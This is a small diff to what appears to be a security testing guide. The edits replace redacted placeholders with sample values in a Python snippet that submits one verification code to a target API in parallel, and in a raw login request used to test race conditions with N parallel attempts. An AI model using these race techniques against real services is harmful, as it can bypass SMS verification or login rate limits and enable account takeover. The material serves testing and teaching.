@@ -155,7 +155,7 @@ code = "123456"  # 获取到的验证码
 
 def submit():
     r = requests.post("https://target.com/api/verify",
-        json={"phone": "<PHONE-REDACTED>", "code": code})
+        json={"phone": "13800138000", "code": code})
     print(r.json())
 
 # 并发提交同一验证码
@@ -639,7 +639,7 @@ POST /api/v1/login HTTP/1.1
 Host: target.example
 Content-Type: application/json
 
-{"email":"<EMAIL-REDACTED>","password":"wrong"}
+{"email":"victim@example.com","password":"wrong"}
 ```
 
 Fire **N** parallel attempts in one wave; compare with **N** sequential attempts.
